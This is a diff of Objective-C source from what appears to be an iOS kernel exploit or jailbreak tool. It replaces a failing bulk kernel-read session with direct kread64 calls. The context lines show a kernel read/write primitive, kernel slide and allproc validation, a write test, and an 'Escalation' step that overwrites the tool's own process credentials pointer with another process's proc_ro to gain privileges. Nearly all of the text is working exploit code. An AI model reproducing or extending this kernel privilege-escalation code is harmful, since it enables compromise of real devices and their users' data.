@@ -1481,31 +1481,10 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         (unsigned long long)info.kernelSlide,
         (unsigned long long)info.capabilities);
 
-    int status = krw_kread_bulk_session_begin();
-    fprintf(stderr, "INTEGRAL: bulk_session_begin status=%d\n", status);
-    if (status != KRWStatusOK) {
-        fprintf(stderr, "INTEGRAL: FATAL bulk session begin: %s\n",
-            [krw_last_error() UTF8String]);
-        [self append:[NSString stringWithFormat:
-            @"INTEGRAL FATAL bulk session begin failed: %@", krw_last_error()]];
-        return status;
-    }
-
-    // v64 DIAGNOSTIC: raw host_statistics before any retarget — verify
-    // the kread64 prime made the freeze stable.
-    {
-        uint32_t diag[4] = {0};
-        mach_msg_type_number_t dc = 4;
-        kern_return_t dkr = host_statistics64(mach_host_self(), 3,
-            (host_info64_t)diag, &dc);
-        uint32_t diag2[4] = {0};
-        mach_msg_type_number_t dc2 = 4;
-        host_statistics64(mach_host_self(), 3, (host_info64_t)diag2, &dc2);
-        BOOL stable = (diag[0] == diag2[0] && diag[1] == diag2[1]);
-        [self append:[NSString stringWithFormat:
-            @"DIAG PRE-RETARGET kr=%d w0=%08x w1=%08x w2=%08x w3=%08x stable=%d",
-            dkr, diag[0], diag[1], diag[2], diag[3], stable ? 1 : 0]];
-    }
+    // v65: NO bulk session — use kread64 (cleanRead) directly.
+    // KBULK session 2 freeze is broken (retargets return stale cpu_load_info).
+    // kread64 works perfectly (~3s per read) and needs no KBULK.
+    [self append:@"INTEGRAL using kread64 (no KBULK session)"];
 
     // v63: Try allproc (DATA segment, readable) instead of kernelBase
     // (TEXT segment, possibly XO under SPTM).
@@ -1531,7 +1510,6 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                      allprocVal < 0xfffffffffffffffeULL;
     if (!magicOk && !allprocOk) {
         [self append:@"INTEGRAL FATAL neither kernel magic nor allproc valid"];
-        krw_kread_bulk_session_end();
         return KRWStatusVerificationFailed;
     }
     if (!magicOk && allprocOk) {
@@ -1736,7 +1714,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B2 target=%@ target_proc_ro=%#llx writeTestOK=%d",
         targetName, targetProcRo, writeTestOK ? 1 : 0]];
 
-    krw_kread_bulk_session_end();
+    // v65: no bulk session to end — kread64 path, no KBULK
 
     // B3: Escalation — write target's proc_ro to our proc+0x18
     // proc+0x18 is a HEAP address. On H18, ANE write (exact-type9) panics
